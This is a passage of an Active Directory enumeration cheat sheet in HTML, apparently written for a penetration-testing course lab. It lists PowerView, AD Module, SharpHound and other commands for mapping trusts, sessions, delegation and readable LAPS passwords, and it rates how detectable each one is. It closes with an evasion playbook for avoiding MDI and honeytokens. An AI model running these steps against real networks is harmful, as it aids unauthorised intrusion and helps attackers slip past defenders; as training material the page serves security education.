+<p class="k k-note"><strong>Reading it:</strong> <code>DB\srvdba</code> from your domain has <code>GenericAll</code> on <code>db14svc</code> in <code>dbvendor.local</code> → change its password and log on with it.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s53">Converting a SID to a name <a class="anchor" href="#AD-Enumeration-Cheatsheet-s53" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+ConvertFrom-SID &lt;sid&gt;
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -Filter &quot;objectSid -eq '&lt;sid&gt;'&quot;
+
+<span class="c"># <bdi dir="ltr">.NET (without any tool)</bdi></span>
+([System.Security.Principal.SecurityIdentifier]'&lt;sid&gt;').Translate([System.Security.Principal.NTAccount])</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It converts the SID to a readable user/group name.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h3 id="AD-Enumeration-Cheatsheet-s54">Hunting (Local Admin &amp; Sessions) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s54" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Find-LocalAdminAccess -Verbose
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+❌ no equivalent</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It goes over every machine in the domain and checks which ones you are Local Admin on (it tries to open the Service Control Manager over SMB / RPC).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> It touches every machine: one of the noisiest commands. The WMI / PSRemoting alternatives are in the other tools section below.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s55">Forest &amp; Trust Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s55" aria-label="Link to this section">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s56">Forest information <a class="anchor" href="#AD-Enumeration-Cheatsheet-s56" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetForest                         <span class="c"> # <bdi dir="ltr">or Get-Forest</bdi></span>
+Get-NetForest -Forest eurocorp.local
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADForest
+Get-ADForest -Identity eurocorp.local</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The forest name, the root domain, the sites, and all the domains.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s57">All the domains in the forest <a class="anchor" href="#AD-Enumeration-Cheatsheet-s57" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetForestDomain -Verbose          <span class="c"> # <bdi dir="ltr">or Get-ForestDomain</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-ADForest).Domains</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The names of all the domains in the forest.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s58">Global Catalogs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s58" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-ForestGlobalCatalog
+Get-ForestGlobalCatalog -Forest eurocorp.local
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADForest | select -ExpandProperty GlobalCatalogs
+Get-ADForest -Identity eurocorp.local | select -ExpandProperty GlobalCatalogs</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The Global Catalog servers in the current forest or another one.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s59">Sites and subnets <a class="anchor" href="#AD-Enumeration-Cheatsheet-s59" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainSite                         <span class="c"> # <bdi dir="ltr">or Get-NetSite (old)</bdi></span>
+Get-DomainSubnet                       <span class="c"> # <bdi dir="ltr">or Get-NetSubnet (old)</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADReplicationSite -Filter *
+Get-ADReplicationSubnet -Filter * | select Name,Site
+Get-ADReplicationSiteLink -Filter *     <span class="c"> # <bdi dir="ltr">the replication cost and schedule between Sites</bdi></span>
+
+<span class="c"># <bdi dir="ltr">which DC is in which Site</bdi></span>
+Get-ADDomainController -Filter * | select Name,Site,IPv4Address</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Sites represent physical/network locations (a branch, a data center, ...), and each Site is tied to specific subnets so any machine can find &quot;its nearest DC&quot;. Why an attacker cares: (1) you learn which location an IP really belongs to, useful for planning lateral movement; (2) branch sites are usually monitored less than HQ, so given the choice, target a DC in a remote Site instead of the main DC; (3) Site Links show the replication schedule, so you can work out when a change (such as SID History injection or an AdminSDHolder backdoor) will reach the rest of the forest.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> An ordinary read of the Configuration partition that every domain machine performs daily (the same idea as a CLDAP ping).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s60">Trusts <a class="anchor" href="#AD-Enumeration-Cheatsheet-s60" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainTrust                       <span class="c"> # <bdi dir="ltr">trusts of the current domain</bdi></span>
+Get-DomainTrust -Domain &lt;domain&gt;
+Get-ForestTrust                       <span class="c"> # <bdi dir="ltr">trusts between forests</bdi></span>
+Get-ForestTrust -Forest eurocorp.local
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADTrust -Filter * | select Source,Target,TGTDelegation,TrustAttributes,Direction,DisallowTransivity,ForestTransitive,IntraForest,SelectiveAuthentication,SIDFilteringForestAware,SID,FilteringQuarantined
+Get-ADTrust -Filter 'IntraForest -ne $true' -Server eurocorp.local    <span class="c"> # <bdi dir="ltr">external trusts only</bdi></span>
+Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' -Server eu.local | select name,objectguid</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The trust map. The most important columns:</p>
+<ul>
+<li><code>Direction</code>: the direction of trust (Inbound / Outbound / Bidirectional)</li>
+<li><code>IntraForest</code>: whether the trust is inside the same forest</li>
+<li><code>SIDFilteringForestAware</code> / <code>FilteringQuarantined</code>: is SID Filtering on? (if not → SID History attacks are possible)</li>
+<li><code>TGTDelegation</code>: is TGT delegation allowed across the trust?</li>
+<li>The last command gets the Trusted Domain Objects (TDOs) directly over LDAP.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s61">Trust types (in pictures) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s61" aria-label="Link to this section">#</a></h4>
+<p><strong>1) Direction:</strong></p>
+<p><strong>2) Transitivity:</strong></p>
+<p><strong>3) Types:</strong></p>
+<h2 id="AD-Enumeration-Cheatsheet-s62"><span class="num">3.</span> Other tools <a class="anchor" href="#AD-Enumeration-Cheatsheet-s62" aria-label="Link to this section">#</a></h2>
+<h3 id="AD-Enumeration-Cheatsheet-s63">Invoke-SessionHunter <a class="anchor" href="#AD-Enumeration-Cheatsheet-s63" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Leo4j/Invoke-SessionHunter"><svg aria-hidden="true"><use href="#i-git"/></svg>Leo4j/Invoke-SessionHunter</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Invoke-SessionHunter -NoPortScan -RawResults | select Hostname,UserSession,Access
+Invoke-SessionHunter -NoPortScan -RawResults -Targets C:\AD\Tools\servers.txt | select Hostname,UserSession,Access</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It finds machines with sessions (such as a Domain Admin&#39;s) by reading the <strong>Remote Registry</strong> (<code>HKEY_USERS</code>), without needing Local Admin. The <code>Access</code> column tells you whether you are admin on the machine. <code>-Targets</code> takes a machine list from a file instead of the whole domain.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> with <code>-Targets</code> (few machines, and it avoids MDI&#39;s detections on <code>NetSessionEnum</code>), <span class="sig high" role="img" aria-label="Loud"></span> across the whole domain.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s64">Find-PSRemotingLocalAdminAccess / Find-WMILocalAdminAccess <a class="anchor" href="#AD-Enumeration-Cheatsheet-s64" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/samratashok"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok</a></p>
+<blockquote>
+<p class="k k-tip">Scripts by Nikhil Mittal (author of the CRTP course), shipped with the lab tools in <code>C:\AD\Tools</code>. The badge points to his GitHub account, not a specific repo.</p>
+</blockquote>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>. C:\AD\Tools\Find-PSRemotingLocalAdminAccess.ps1
+Find-PSRemotingLocalAdminAccess
+
+. C:\AD\Tools\Find-WMILocalAdminAccess.ps1
+Find-WMILocalAdminAccess -ComputerFile C:\AD\Tools\servers.txt</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Alternatives to <code>Find-LocalAdminAccess</code>: they try to connect to each machine over <strong>PowerShell Remoting (5985)</strong> or <strong>WMI (135 + dynamic RPC)</strong>. If the connection succeeds, you are Local Admin. Useful when SMB is blocked.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Logon attempts on many machines (Event 4624 / 4625 on each one). Use a specific machine list if you can.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s65">SharpView <a class="anchor" href="#AD-Enumeration-Cheatsheet-s65" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/tevora-threat/SharpView"><svg aria-hidden="true"><use href="#i-git"/></svg>tevora-threat/SharpView</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\SharpView.exe Get-DomainUser -Identity &lt;user&gt;
+.\SharpView.exe Get-DomainGroupMember -Identity &quot;Domain Admins&quot;
+.\SharpView.exe Find-LocalAdminAccess</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A C# version of PowerView with the same command names and parameters. Useful when PowerShell is blocked or monitored (Constrained Language Mode / Script Block Logging), or with <code>execute-assembly</code> in a C2.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Not recorded in Script Block Logging, but Defender knows the binary if it is written to disk. The queries themselves have the same OPSEC as the matching PowerView command.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s66">SharpHound + BloodHound <a class="anchor" href="#AD-Enumeration-Cheatsheet-s66" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/SpecterOps/SharpHound"><svg aria-hidden="true"><use href="#i-git"/></svg>SpecterOps/SharpHound</a>
+<a class="tool" dir="ltr" href="https://github.com/SpecterOps/BloodHound"><svg aria-hidden="true"><use href="#i-git"/></svg>SpecterOps/BloodHound</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\SharpHound.exe -c All                <span class="c"> # <bdi dir="ltr">everything</bdi></span>
+.\SharpHound.exe -c DCOnly             <span class="c"> # <bdi dir="ltr">LDAP only, from the DC (quieter)</bdi></span>
+.\SharpHound.exe -c All --stealth      <span class="c"> # <bdi dir="ltr">reduces the number of machines it touches</bdi></span>
+.\SharpHound.exe -c Session --loop     <span class="c"> # <bdi dir="ltr">collects sessions at intervals</bdi></span>
+
+<span class="c"># <bdi dir="ltr">the PowerShell version</bdi></span>
+. .\SharpHound.ps1
+Invoke-BloodHound -CollectionMethod All</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <strong>SharpHound</strong> is the collector: it gathers users, groups, ACLs, sessions and trusts into a zip file. <strong>BloodHound</strong> draws them as a graph and automatically computes the <strong>shortest path to Domain Admin</strong>. It covers nearly everything in this cheat sheet in one go.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> with <code>-c All</code> (huge LDAP + SMB to every machine; MDI and EDRs know it). <span class="sig med" role="img" aria-label="Medium"></span> with <code>-c DCOnly</code>.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s67">SharpADWS <a class="anchor" href="#AD-Enumeration-Cheatsheet-s67" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/wh0amitz/SharpADWS"><svg aria-hidden="true"><use href="#i-git"/></svg>wh0amitz/SharpADWS</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SharpADWS.exe Cache                                  <span class="c"> # <bdi dir="ltr">cache: every account's name → its SID</bdi></span>
+SharpADWS.exe Acl -user                              <span class="c"> # <bdi dir="ltr">ACLs for all users (-groups / -computers / -gpos)</bdi></span>
+SharpADWS.exe Acl -dn &quot;CN=Users,DC=us,DC=techcorp,DC=local&quot; -scope Subtree -rid 1000  <span class="c"> # <bdi dir="ltr">ACLs for users with RID &gt; 1000</bdi></span>
+SharpADWS.exe DCSync -action list                    <span class="c"> # <bdi dir="ltr">who has DCSync</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A C# tool that talks to <strong>ADWS (9389)</strong> exactly like the AD Module (not LDAP 389). It returns ACLs, ADCS and delegations, with a <strong>Severity</strong> column that marks dangerous rights. It builds a SID <strong>cache</strong> first to reduce the number of queries.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> ADWS traffic resembles normal administration tools, and network-based detection (such as MDI) is not as easy as with LDAP.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s68">ADSearch <a class="anchor" href="#AD-Enumeration-Cheatsheet-s68" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/tomcarver16/ADSearch"><svg aria-hidden="true"><use href="#i-git"/></svg>tomcarver16/ADSearch</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\ADSearch.exe --search &quot;(objectCategory=user)&quot; --attributes samaccountname,description
+.\ADSearch.exe --search &quot;(&amp;(objectCategory=group)(cn=*Admins*))&quot;
+.\ADSearch.exe --domain-admins</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A C# tool that runs LDAP queries with any filter you write and returns only the attributes you choose. Lighter than PowerView, and you control the size of the query.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span> depending on the filter. Specific queries are far quieter than pulling everything.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s69">StandIn <a class="anchor" href="#AD-Enumeration-Cheatsheet-s69" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/FuzzySecurity/StandIn"><svg aria-hidden="true"><use href="#i-git"/></svg>FuzzySecurity/StandIn</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\StandIn.exe --object samaccountname=&lt;user&gt;    <span class="c"> # <bdi dir="ltr">an object's properties</bdi></span>
+.\StandIn.exe --group &quot;Domain Admins&quot;           <span class="c"> # <bdi dir="ltr">Members of a group</bdi></span>
+.\StandIn.exe --delegation                      <span class="c"> # <bdi dir="ltr">accounts with Delegation</bdi></span>
+.\StandIn.exe --asrep                           <span class="c"> # <bdi dir="ltr">accounts without Kerberos Pre-Auth</bdi></span>
+.\StandIn.exe --spn                             <span class="c"> # <bdi dir="ltr">accounts with an SPN (Kerberoastable)</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A small C# tool for AD post-exploitation: enumeration of users, groups, delegation and ASREPRoastable / Kerberoastable accounts, plus ACL changes.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span> Specific LDAP queries. <code>--spn</code> and <code>--asrep</code> are <span class="sig med" role="img" aria-label="Medium"></span> (MDI watches SPN enumeration).</p>
+<h2 id="AD-Enumeration-Cheatsheet-s70"><span class="num">4.</span> The quietest way (Most OPSEC Playbook) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s70" aria-label="Link to this section">#</a></h2>
+<figure><img src="../images/diag-enum-opsec-ladder.png" alt="How loud each protocol is in enumeration" width="1500" height="374" loading="lazy" decoding="async"><figcaption><span class="sig low" role="img" aria-label="Quiet"></span> <strong>ADWS</strong> (9389): AD Module, SOAPHound and SharpADWS → <span class="sig med" role="img" aria-label="Medium"></span> <strong>LDAP</strong>: PowerView, ADSearch, StandIn and <code>[adsisearcher]</code> (large filters are monitored) → <span class="sig high" role="img" aria-label="Loud"></span> <strong>SMB/RPC to every machine</strong>: Find-LocalAdminAccess, sessions and <code>SharpHound -c All</code>.</figcaption></figure>
+<blockquote>
+<p class="k k-lab"><strong>Worked example: an environment with MDI</strong><br>
+Instead of <code>SharpHound -c All</code> (which goes over every machine): (1) users/groups/computers/ACLs with the <strong>AD Module</strong> over ADWS with specific <code>-Properties</code> → (2) BloodHound data with <strong>SOAPHound</strong> (ADWS) → (3) sessions with <code>Invoke-SessionHunter -Targets servers.txt</code> on <strong>the important servers only</strong> → (4) no <code>Find-LocalAdminAccess</code> across the whole domain; try only the machines BloodHound pointed to.</p>
+</blockquote>
+<h3 id="AD-Enumeration-Cheatsheet-s71">Which tool is quieter? <a class="anchor" href="#AD-Enumeration-Cheatsheet-s71" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Tool</th>
+<th>Protocol</th>
+<th>On disk?</th>
+<th>Script Block Logging</th>
+<th>Detection</th>
+</tr>
+</thead><tbody><tr>
+<td>PowerView</td>
+<td>LDAP 389</td>
+<td>✅ / in memory</td>
+<td>✅ logged + AMSI knows it</td>
+<td><span class="sig high" role="img" aria-label="Loud"></span></td>
+</tr>
+<tr>
+<td>SharpView / SharpHound</td>
+<td>LDAP + SMB</td>
+<td>✅</td>
+<td>❌</td>
+<td><span class="sig high" role="img" aria-label="Loud"></span> known signatures</td>
+</tr>
+<tr>
+<td><code>net.exe</code></td>
+<td>SAMR (RPC)</td>
+<td>—</td>
+<td>❌</td>
+<td><span class="sig med" role="img" aria-label="Medium"></span> MDI detects SAMR recon</td>
+</tr>
+<tr>
+<td><strong>AD Module</strong></td>
+<td><strong>ADWS 9389</strong></td>
+<td>Signed DLL</td>
+<td>✅ but the commands look like normal administration</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+</tr>
+<tr>
+<td><strong>SOAPHound</strong></td>
+<td><strong>ADWS 9389</strong></td>
+<td>✅</td>
+<td>❌</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span></td>
+</tr>
+<tr>
+<td><code>[adsisearcher]</code> (.NET built-in)</td>
+<td>LDAP 389</td>
+<td>❌ no tool at all</td>
+<td>✅</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span></td>
+</tr>
+</tbody></table></div>
+<p><strong>In short:</strong></p>
+<ul>
+<li>🥇 <strong>AD Module</strong> for interactive work: signed by Microsoft, and its traffic goes over <strong>ADWS</strong>, the same thing a domain admin uses in <code>dsa.msc</code> and PowerShell. ADWS is encrypted and turned into LDAP inside the DC itself, so tools like MDI that analyze LDAP traffic on the network see less.</li>
+<li>🥈 <strong>SOAPHound</strong> instead of SharpHound when you need BloodHound data: it collects everything over ADWS without touching a single machine.</li>
+<li>🥉 <strong><code>[adsisearcher]</code></strong> if you cannot load anything: it is part of .NET itself, with no file and no import.</li>
+</ul>
+<h3 id="AD-Enumeration-Cheatsheet-s72">General OPSEC rules (apply them to every command) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s72" aria-label="Link to this section">#</a></h3>
+<ol>
+<li><strong>Limit the attributes:</strong> do not use <code>-Properties *</code>; ask only for what you need (<code>-Properties description,adminCount</code>).</li>
+<li><strong>Limit the filter:</strong> a specific <code>-LDAPFilter</code> is better than <code>-Filter *</code> followed by filtering in PowerShell.</li>
+<li><strong>The same DC:</strong> use a fixed <code>-Server &lt;DC&gt;</code> so the traffic is not spread out oddly.</li>
+<li><strong>Stay away from Honeytokens:</strong> before touching a user, check <code>logonCount</code>, <code>lastLogonTimestamp</code> and <code>pwdLastSet</code>: an &quot;admin&quot; account that has never logged in = a trap.</li>
+<li><strong>Stay away from <code>net user /domain</code> and <code>net group /domain</code>:</strong> they use <strong>SAMR</strong>, which MDI detects.</li>
+<li><strong>Do not touch the machines:</strong> anything you can learn from LDAP or SYSVOL, learn it there. Scanning machines (SMB / RPC / WMI) is the last resort, and only on specific machines.</li>
+<li><strong>Spread it over time:</strong> do not do all the enumeration in one minute. A query now and then looks more natural than 500 in a row.</li>
+<li><strong>Save and work offline:</strong> pull the data once, save it (<code>Export-Clixml</code>), and work on it without going back to the DC.</li>
+</ol>
+<h3 id="AD-Enumeration-Cheatsheet-s73">AD Module – everything in the quietest way <a class="anchor" href="#AD-Enumeration-Cheatsheet-s73" aria-label="Link to this section">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s74">Setup <a class="anchor" href="#AD-Enumeration-Cheatsheet-s74" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Import-Module C:\AD\Tools\ADModule-master\Microsoft.ActiveDirectory.Management.dll
+Import-Module C:\AD\Tools\ADModule-master\ActiveDirectory\ActiveDirectory.psd1
+$DC  = (Get-ADDomainController -Discover).HostName[0]  <span class="c"> # <bdi dir="ltr">one fixed DC</bdi></span>
+$DN  = (Get-ADDomain -Server $DC).DistinguishedName
+New-Item -ItemType Directory -Force .\loot | Out-Null</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It imports the module, picks one DC to use in every command, saves the domain&#39;s DN and creates a folder for the results.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s75">Domain + Policy + DCs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s75" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ADDomain -Server $DC | select DNSRoot,DomainSID,PDCEmulator,ParentDomain,ChildDomains
+Get-ADDefaultDomainPasswordPolicy -Server $DC | select MinPasswordLength,LockoutThreshold,LockoutObservationWindow
+Get-ADDomainController -Filter * -Server $DC | select HostName,IPv4Address,OperatingSystem</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All the domain information, the SID, the password policy and the DCs in 3 small queries.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s76">Users (once, with only the important attributes) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s76" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$users = Get-ADUser -Filter * -Server $DC -Properties description,adminCount,memberOf,servicePrincipalName,userAccountControl,sidHistory,logonCount,lastLogonTimestamp,pwdLastSet
+$users | Export-Clixml .\loot\users.xml</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <strong>One</strong> query gets everything you need about users, and all filtering afterwards happens offline on <code>$users</code> without talking to the DC again:</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$users | ?{$_.adminCount -eq 1} | select samaccountname                                 <span class="c"> # <bdi dir="ltr">privileged users</bdi></span>
+$users | ?{$_.description} | select samaccountname,description                          <span class="c"> # <bdi dir="ltr">the Description</bdi></span>
+$users | ?{$_.sidHistory} | select samaccountname,sidHistory                            <span class="c"> # <bdi dir="ltr">SID History</bdi></span>
+$users | ?{$_.servicePrincipalName} | select samaccountname,servicePrincipalName        <span class="c"> # <bdi dir="ltr">Kerberoastable</bdi></span>
+$users | ?{$_.userAccountControl -band 4194304} | select samaccountname                 <span class="c"> # <bdi dir="ltr">without Pre-Auth (ASREPRoast)</bdi></span>
+$users | ?{$_.userAccountControl -band 524288} | select samaccountname                  <span class="c"> # <bdi dir="ltr">Unconstrained Delegation</bdi></span>
+$users | ?{$_.adminCount -eq 1 -and $_.logonCount -eq 0} | select samaccountname        <span class="c"> # <bdi dir="ltr">⚠️ probably a Honeytoken</bdi></span></code></pre></div>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span> One query instead of dozens. If the domain is very large, split it by OU with <code>-SearchBase</code>.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s77">Computers <a class="anchor" href="#AD-Enumeration-Cheatsheet-s77" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$computers = Get-ADComputer -Filter * -Server $DC -Properties dNSHostName,operatingSystem,userAccountControl,msDS-AllowedToDelegateTo,msDS-AllowedToActOnBehalfOfOtherIdentity,ms-Mcs-AdmPwd,lastLogonTimestamp
+$computers | Export-Clixml .\loot\computers.xml
+
+$computers | select dNSHostName,operatingSystem
+$computers | ?{$_.userAccountControl -band 524288} | select dNSHostName      <span class="c"> # <bdi dir="ltr">Unconstrained Delegation (excluding DCs)</bdi></span>
+$computers | ?{$_.'msDS-AllowedToDelegateTo'} | select dNSHostName,msDS-AllowedToDelegateTo  <span class="c"> # <bdi dir="ltr">Constrained Delegation</bdi></span>
+$computers | ?{$_.'ms-Mcs-AdmPwd'} | select dNSHostName,ms-Mcs-AdmPwd        <span class="c"> # <bdi dir="ltr">the LAPS passwords you can read</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All machines + delegation + LAPS in one query, with offline filtering. ⚠️ If you do not want to touch <code>ms-Mcs-AdmPwd</code> (it may be audited), remove it from Properties.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> (without <code>-Ping</code>: you never touch the machines)</p>
+<h4 id="AD-Enumeration-Cheatsheet-s78">Groups + Members <a class="anchor" href="#AD-Enumeration-Cheatsheet-s78" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$groups = Get-ADGroup -Filter * -Server $DC -Properties member,adminCount
+$groups | Export-Clixml .\loot\groups.xml
+
+Get-ADGroupMember -Identity 'Domain Admins' -Recursive -Server $DC | select samaccountname
+Get-ADPrincipalGroupMembership -Identity $env:USERNAME -Server $DC | select name</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All groups with their members (the <code>member</code> attribute) at once. Afterwards you can look up any group&#39;s members offline from <code>$groups</code>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Reading the <code>member</code> attribute over LDAP/ADWS is far quieter than <code>net group /domain</code> (SAMR).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s79">OUs + GPOs + Restricted Groups (without touching machines) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s79" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ADOrganizationalUnit -Filter * -Server $DC -Properties gPLink | select Name,DistinguishedName,gPLink | Export-Clixml .\loot\ous.xml
+$gpos = Get-ADObject -SearchBase &quot;CN=Policies,CN=System,$DN&quot; -Filter 'objectClass -eq &quot;groupPolicyContainer&quot;' -Server $DC -Properties displayName,gPCFileSysPath
+$gpos | select displayName,Name,gPCFileSysPath
+
+<span class="c"># <bdi dir="ltr">Local Admins through GPO = Restricted Groups and Group Policy Preferences</bdi></span>
+$gpos | %{
+  $p = $_.gPCFileSysPath
+  Get-Content &quot;$p\Machine\Microsoft\Windows NT\SecEdit\GptTmpl.inf&quot; -ErrorAction SilentlyContinue | Select-String 'Group Membership' -Context 0,10
+  Get-Content &quot;$p\Machine\Preferences\Groups\Groups.xml&quot; -ErrorAction SilentlyContinue
+}</code></pre></div>
